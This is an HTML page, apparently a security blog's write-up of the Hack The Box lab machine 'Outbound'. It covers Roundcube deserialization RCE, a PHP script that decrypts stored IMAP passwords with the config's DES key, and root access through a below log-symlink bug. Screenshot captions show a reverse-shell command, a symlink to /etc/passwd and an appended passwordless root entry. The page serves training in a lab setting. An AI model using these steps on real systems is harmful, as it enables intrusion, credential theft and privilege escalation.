@@ -1,0 +1,184 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Outbound - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Outbound, an easy Hack The Box machine: a Roundcube deserialization RCE, decrypting stored IMAP passwords, and a symlink bug in below for root.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Outbound</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-07-24">July 24, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>17 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Roundcube</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">Docker</span>
+                <span class="writeup-tag">DES Decryption</span>
+                <span class="writeup-tag">Symlink</span>
+                <span class="writeup-tag">CVE-2025-27591</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/outbound/outbound.png" alt="Outbound" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Outbound starts with credentials for <code>tyler</code> / <code>LhKL1o9Nm3X2</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/01.png" alt=") nmap -p- --open --min-rate 5000 -sS -n -Pn -vvv -oG allports 10.10.11.77" width="885" height="513" loading="lazy" decoding="async"></figure>
+<p>Only SSH and HTTP are exposed:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/02.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-07-24 16:39 EDT" width="1031" height="452" loading="lazy" decoding="async"></figure>
+<p>The IP redirects to a subdomain that serves webmail:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/03.png" alt="http://10.10.11.77 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1.24." width="1895" height="168" loading="lazy" decoding="async"></figure>
+<p>It is Roundcube. The version matters here, since Roundcube has had several ugly CVEs through 2024-2025:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/04.png" alt=") searchsploit Roundcube" width="1832" height="448" loading="lazy" decoding="async"></figure>
+<p>Checking searchsploit and the fingerprint, it lines up with 1.6.1, which is vulnerable to CVE-2025-49113 - a deserialization issue reachable through a crafted image upload:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/05.png" alt="Tcnail.set_env(task:login, standard_windows :false, locale" width="798" height="53" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/06.png" alt="1 jun 2011 — Download your version of Roundcube. Stable version - 1.6.11 LTS versions Long" width="702" height="215" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/07.png" alt="5 jun 2025 — The vulnerabilty CVE-2025-49113, which allows remote code execution by authen" width="819" height="148" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/08.png" alt="“This exploit targets a deserialization vulnerabilty in Roundcube Webmal versions 1.5.0 th" width="710" height="118" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/09.png" alt="$uploadUrl = $baseUrl . &#x27;/?_task=settings&amp; framed=1&amp; remote=1&amp; from=edit-!xxx&amp;_ id=&amp; uploa" width="1585" height="130" loading="lazy" decoding="async"></figure>
+
+<h2 id="rce">Roundcube RCE</h2>
+<p>The first public PoC only confirms the endpoint is vulnerable; it does not give us code execution:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/10.png" alt="php CVE-2025-49113.php http://mail.outbound.htb tyler LhKL109Nm3X2 &#x27;ping -c 1 10.10.14.1" width="992" height="585" loading="lazy" decoding="async"></figure>
+<p>A different script does, and it drops a shell as <code>www-data</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/11.png" alt="php exploit.php http://mail.outbound.htb/ tyler LhKL109Nm3X2 &#x27;bash -c bash -i &amp; /dev/t" width="1269" height="521" loading="lazy" decoding="async"></figure>
+
+<h2 id="config">Configuration and the email server</h2>
+<p>Inside the container we list sockets and the mail directories. Dovecot is handling IMAP, and Roundcube's config is right there:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/12.png" alt="Netid State Recv-Q Send-Q Local Address:Port Peer Address: Process" width="1831" height="368" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/13.png" alt="drwxrwsr-x 1 root mail 4096 Jul 2" width="717" height="306" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/14.png" alt="1 jacob mail 8 Jul 9 12:41 dovecot-uidvalidity" width="1065" height="349" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/15.png" alt="especialmente un servidor IMAP y POP3, conocido por su seguridad y" width="699" height="369" loading="lazy" decoding="async"></figure>
+<p>The config file is gold. It defines a <code>des_key</code> and the cipher used to encrypt stored IMAP passwords:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/16.png" alt="// NOTE: for SQLite use absolute path (Linux): &#x27;sqlite:////full/path/to/sqlite. db7mode—06" width="984" height="113" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/17.png" alt="username  mail_host  created  last_login  failed_login  failed_login_counter  langua" width="1918" height="429" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/18.png" alt="// but you can choose e.g. AES-256-CBC which we consider a better choice." width="851" height="126" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/19.png" alt="www-data@mail:/var/www/html/roundcube/config$ su tyler" width="666" height="94" loading="lazy" decoding="async"></figure>
+<p>That matters because Roundcube does not store passwords in clear text, but it has to be able to decrypt them to log into IMAP for the user. So the encrypted value plus the key is effectively the password.</p>
+<p>Tyler's password works for IMAP too, so we pivot to his user:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/20.png" alt="———— Executable files potentially added by user (limit 70)" width="837" height="204" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/21.png" alt="1: lo: LOOPBACK,UP,LOWER_UP mtu 65536 qdisc noqueue state UNKNOWN group default qlen 100" width="1027" height="317" loading="lazy" decoding="async"></figure>
+<p>We are in a Docker container. The default gateway is <code>172.17.0.1</code>, and port 22 on it is open, which is the host:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/22.png" alt="tyler@mail:/tmp$ hostname -I" width="343" height="96" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/23.png" alt="tyler@mail:/tmp$ echo &#x27;&#x27;  /dev/tcp/172.17.0.1/22" width="636" height="171" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/24.png" alt="drwxrwsr-x 1 root mail 4096 Jul 24" width="581" height="239" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/25.png" alt="11fGk6MTCc1MzM5MzUSNj t0aW1lem9uZXxz0jE401IBdGxhbnRpYy9SZX1ramF2als 101NUT1IBROVfU1BFQOLBT" width="1919" height="766" loading="lazy" decoding="async"></figure>
+
+<h2 id="jacob">Jacob's session and password</h2>
+<p>Looking at the mailboxes, jacob is the only user with actual mail. That makes him the next target. Roundcube keeps its sessions in the database or in files, and we can read them:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/26.png" alt="dCI7cGFnZXxp0jE7bWIveHxz0jU6Ik10Qk9YIjtzb3J0X2NvbHxZ0jA6I117c29ydFIvemR1cnxz0jQ6IKRFUOMi0I" width="1911" height="371" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/27.png" alt="onfa:2: H ))user idi:1; usernames Sz acob storage hosts:9:localhost;storage_por" width="1885" height="222" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/28.png" alt="Ly otyle editor - fgd Ferformance 3 Memory:" width="603" height="213" loading="lazy" decoding="async"></figure>
+<p>The session blob is base64 and contains a URL-encoded array with a <code>password</code> field - the encrypted IMAP password for that user:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/29.png" alt="dCI7czoxNDoiZGFOYS1sYWI1bC1tc2ci03M6MTg6I1R0ZSBsaXNOIGLzIGVtcHRSL117cz0301jb2x1bW521jth0j" width="1492" height="319" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/30.png" alt="storage_porti:143;storage_ss1b:@;passwords:32:L7RvO0A8TuwIAr67kITxxcSgnIk2" width="1906" height="153" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/31.png" alt="// YOUR KEY MUST BE DIFFERENT THAN THE SAMPLE VALUE FOR SECURITY REASONS" width="809" height="137" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/32.png" alt="// but you can choose e.g. AES-256-CBC which we consider a better choice." width="851" height="126" loading="lazy" decoding="async"></figure>
+<p>We try hijacking the session cookie directly. It fails for an interesting reason: the <code>roundcube_sessauth</code> value includes a creation timestamp, and the server rejects stale sessions. Jacob's is from June while we are working in July:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/33.png" alt="Contrasefia descifrada: LhKL109Nm3X" width="512" height="235" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/34.png" alt="@) Ewlordvortex/Academia/maquinas/maquina/content  &amp; D v" width="897" height="185" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/35.png" alt="5hbWV8czo101JqYWNVYiI7c3RvemFnZV90b3N0THME0To1bGI  YWxob3NOI j tzdG9yYWd1X3BvcnR8aToxNDM7" width="1894" height="307" loading="lazy" decoding="async"></figure>
+<p>So we go after the encrypted password instead. Its format is base64, with the first 8 bytes as the IV and the rest as the ciphertext, decrypted with DES-EDE3-CBC and the key from the config:</p>
+<pre data-language="php"><code>&lt;?php
+$encrypted_base64 = '&lt;redacted&gt;';
+$des_key = 'rcmail-!24ByteDESkey*Str';
+$cipher_method = 'DES-EDE3-CBC';
+
+$encrypted = base64_decode($encrypted_base64);
+$iv_size = openssl_cipher_iv_length($cipher_method);
+$iv = substr($encrypted, 0, $iv_size);
+$ciphertext = substr($encrypted, $iv_size);
+
+$decrypted_raw = openssl_decrypt($ciphertext, $cipher_method, $des_key, OPENSSL_RAW_DATA, $iv);
+
+// Roundcube appends a canary byte, so drop the last character
+$decrypted_final = substr($decrypted_raw, 0, -1);
+echo "Final password: '$decrypted_final'\n";</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/36.png" alt="ICOQLUSFIOUTOLLLFEYS15AANDL JTZU JEYULITLANZ TWA LALXPCIQLUSMON T Qo LmRnd!" width="656" height="103" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/37.png" alt="Ciphertext (hex):0902bebb9084f1c5c4a09c8936e409bf" width="754" height="306" loading="lazy" decoding="async"></figure>
+<p>The first version of the script "worked" but produced a password that failed - it was trimming one character too many, because of how it handled the trailing canary byte. The verbose version, printing hex and lengths, made the off-by-one obvious:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/38.png" alt="tyler@mail:/var/www/html/roundcube/config$ su jacob" width="644" height="224" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/39.png" alt="Please use the following credentials to log into your account: gy4wr3alevpd" width="772" height="446" loading="lazy" decoding="async"></figure>
+<p>With the cleaned password we switch to jacob:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/40.png" alt="Reply Replyall Forward  Delete Print" width="1134" height="384" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/41.png" alt="env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\" width="1332" height="199" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/42.png" alt="L7RvO0A8TuwJAr67kITxxcSgnlk25Am/" width="1663" height="555" loading="lazy" decoding="async"></figure>
+
+<h2 id="below">Root through below</h2>
+<p>Jacob is on the host, not in the container. Enumerating the host shows port 5000 open, and that service is <code>below</code>, a system monitoring tool:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/43.png" alt="https /. /boak hacktricks.wiki/en/linux-hardening/privilege-escalation/index .htm l#open-p" width="982" height="266" loading="lazy" decoding="async"></figure>
+<p><code>below</code> has CVE-2025-27591: incorrect permission assignment on <code>/var/log/below</code>. The log file is world-writable and, crucially, the daemon follows it as a symlink:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/44.png" alt="Incorrect Permission Assignment for Critical Resource in below" width="1122" height="604" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/45.png" alt="CVEID" width="169" height="92" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/46.png" alt="jacob@outboun" width="872" height="325" loading="lazy" decoding="async"></figure>
+<p>There is a public PoC, but the manual path is just as quick:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/47.png" alt="C  % github.com/BridgerAlderson/CVE-2025-27591-PoC/blob/main/exploit.py" width="1387" height="927" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/48.png" alt="! /var/log/below/error_root.log is a regular file. Removing it..." width="1213" height="570" loading="lazy" decoding="async"></figure>
+<p>We point <code>error_root.log</code> at <code>/etc/passwd</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/49.png" alt="jacob@outbound:/tmp$ 1n -sf /etc/passwd /var/log/below/error_root.log" width="827" height="125" loading="lazy" decoding="async"></figure>
+<p>Then we build a passwd line for a new root-level user:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/50.png" alt="jacob@outbound:/tmp$ echo &#x27;attacker::0:0:attacker:/root:/bin/bash&#x27;  /tmp/payload" width="834" height="48" loading="lazy" decoding="async"></figure>
+<p>Running <code>sudo below record</code> makes the log writable by anyone:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/51.png" alt="/var/log/below/store/index_01753401600: EAGAIN: Try again" width="1197" height="172" loading="lazy" decoding="async"></figure>
+<p>And anything we append to the log lands in <code>/etc/passwd</code>. Once our user is in there, <code>su</code> gives us root:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/outbound/52.png" alt="jacob@outbound:/tmp$ cat /tmp/payload  /var/log/below/error_root.log" width="818" height="107" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Why the symlink matters</h2>
+<p>Normally an attacker cannot write to <code>/etc/passwd</code>, even though the file has to be readable by everyone. The bug is that <code>below</code> opens its own log file without refusing symlinks, and then relaxes the permissions on whatever it opened. By pointing its log at <code>/etc/passwd</code>, the tool happily turns a target we do not control into a file we <em>do</em> control - and the write happens with root's privileges.</p>
+
+        </div>
+  </article>
+</body>
+</html>
